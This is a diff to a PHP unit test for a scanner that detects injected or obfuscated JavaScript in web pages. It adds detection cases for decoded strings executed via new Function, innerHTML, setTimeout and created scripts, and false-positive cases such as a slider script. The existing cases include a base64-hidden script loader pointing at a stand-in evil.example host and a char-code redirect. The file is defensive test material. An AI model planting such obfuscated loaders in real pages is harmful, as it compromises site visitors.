@@ -16,6 +16,11 @@ final class GuardiaInjectTest extends TestCase
             'eval' => ['<p>Hi</p><script>eval(function(p,a,c,k,e,d){return p}("x"))</script>', Inject::EVAL],
             'atob' => ['<script type="text/javascript">var s=document.createElement("script");s.src=atob("aHR0cHM6Ly9ldmlsLmV4YW1wbGUvai5qcw==");document.head.appendChild(s);</script>', Inject::DECODE],
             'document.write unescape' => ['<script>document.write(unescape("%3Cscript%20src%3D%22http%3A%2F%2Fx%22%3E"))</script>', Inject::DECODE],
+            'decoded into a variable, then run' => ['<script>var c=atob("YWxlcnQoMSk=");new Function(c)();</script>', Inject::DECODE],
+            'decoded into innerHTML' => ['<script>document.body.innerHTML = decodeURIComponent(atob("JTNDaW1nJTNF"));</script>', Inject::DECODE],
+            'decoded into insertAdjacentHTML' => ["<script>document.body.insertAdjacentHTML('beforeend', atob('PGlmcmFtZT4='));</script>", Inject::DECODE],
+            'decoded into setTimeout' => ['<script>setTimeout(unescape("%61%6C%65%72%74%28%31%29"), 10);</script>', Inject::DECODE],
+            'decoded into a created script text' => ['<script>let k = atob("YWxlcnQoMSk="); const s = document.createElement(\'script\'); s.text = k; document.head.appendChild(s);</script>', Inject::DECODE],
             'char codes' => ['<script>var u=String.fromCharCode(104,116,116,112,115,58,47,47,101,118,105,108);location=u</script>', Inject::CHAR_CODES],
             'obfuscator' => ['<script>var _0x3f2a=["\x68\x72\x65\x66"];window[_0x3f2a[0]]="x";</script>', Inject::OBFUSCATED],
             'hex' => ['<script>var a="' . str_repeat('\x41', 25) . '";</script>', Inject::HEX],
@@ -47,6 +52,10 @@ final class GuardiaInjectTest extends TestCase
             'json-ld' => ['<script type="application/ld+json">{"@context":"https://schema.org","@type":"Organization","name":"X"}</script>'],
             'a word that contains eval' => ['<script>var medieval = 1; retrieval(medieval);</script>'],
             'text that talks about eval' => ['<p>Never use eval() in your code.</p>'],
+            // Slider Revolution 7 on sant-francesc.eu (5-dic-2026): decodes an image address and only compares it.
+            'slider decodes an image address' => ['<script>for(const o in t){let n=t[o].dataset.src;n&&s(atob(t[o].dataset.dbsrc),e)&&(i=_tpt.pickSrc({n1:n}))}const r=document.createElement("div");l&&(r.innerHTML=l);setTimeout(()=>_tpt.updateSlide(),50);</script>'],
+            'decoded image address into an image' => ['<script>var img=document.createElement("img");img.src=atob("aHR0cHM6Ly94LmV4YW1wbGUvYS5qcGc=");document.body.appendChild(img);</script>'],
+            'decoded text shown as text' => ['<script>var m=atob("SG9sYQ==");el.textContent=m;</script>'],
             'a 10px iframe' => ['<iframe src="https://x.example/" width="10" height="100"></iframe>'],
             'empty' => [''],
         ];
